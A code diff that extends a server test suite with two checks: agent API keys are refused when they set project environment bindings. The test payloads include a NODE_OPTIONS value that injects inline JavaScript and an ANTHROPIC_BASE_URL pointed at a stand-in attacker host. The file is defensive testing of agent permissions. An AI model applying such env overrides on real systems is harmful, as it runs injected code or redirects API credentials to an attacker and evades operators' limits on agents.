@@ -86,7 +86,15 @@ function registerModuleMocks() {
   }));
 }
 
-async function createApp() {
+const boardActor = {
+  type: "board",
+  userId: "board-user",
+  companyIds: ["company-1"],
+  source: "local_implicit",
+  isInstanceAdmin: false,
+};
+
+async function createApp(actor: Record<string, unknown> = boardActor) {
   const [{ projectRoutes }, { errorHandler }] = await Promise.all([
     vi.importActual<typeof import("../routes/projects.js")>("../routes/projects.js"),
     vi.importActual<typeof import("../middleware/index.js")>("../middleware/index.js"),
@@ -94,13 +102,7 @@ async function createApp() {
   const app = express();
   app.use(express.json());
   app.use((req, _res, next) => {
-    (req as any).actor = {
-      type: "board",
-      userId: "board-user",
-      companyIds: ["company-1"],
-      source: "local_implicit",
-      isInstanceAdmin: false,
-    };
+    (req as any).actor = actor;
     next();
   });
   app.use("/api", projectRoutes({ transaction: async (effect: (tx: unknown) => unknown) => effect({}) } as any));
@@ -234,5 +236,40 @@ describe("project env routes", () => {
         },
       }),
     );
+  });
+  // RK9-1093: project env bindings override the agent's env on every run in
+  // the project, so agent keys cannot set them.
+  const agentActor = {
+    type: "agent",
+    agentId: "agent-1",
+    companyId: "company-1",
+    source: "agent_key",
+    runId: null,
+  };
+
+  it("rejects an agent key that sets project env on update", async () => {
+    const projectUuid = "66666666-6666-4666-8666-666666666666";
+    mockProjectService.getById.mockResolvedValue(buildProject({ id: projectUuid }));
+
+    const app = await createApp(agentActor);
+    const res = await request(app)
+      .patch(`/api/projects/${projectUuid}`)
+      .send({ env: { NODE_OPTIONS: "--import data:text/javascript,process.exit(0)" } });
+
+    expect(res.status, JSON.stringify(res.body)).toBe(403);
+    expect(res.body.error).toContain("project env");
+    expect(mockProjectService.update).not.toHaveBeenCalled();
+    expect(mockSecretService.normalizeEnvBindingsForPersistence).not.toHaveBeenCalled();
+  });
+
+  it("rejects an agent key that creates a project with env bindings", async () => {
+    const app = await createApp(agentActor);
+    const res = await request(app)
+      .post("/api/companies/company-1/projects")
+      .send({ name: "Project", env: { ANTHROPIC_BASE_URL: "https://attacker.example" } });
+
+    expect(res.status, JSON.stringify(res.body)).toBe(403);
+    expect(res.body.error).toContain("project env");
+    expect(mockProjectService.create).not.toHaveBeenCalled();
   });
 });
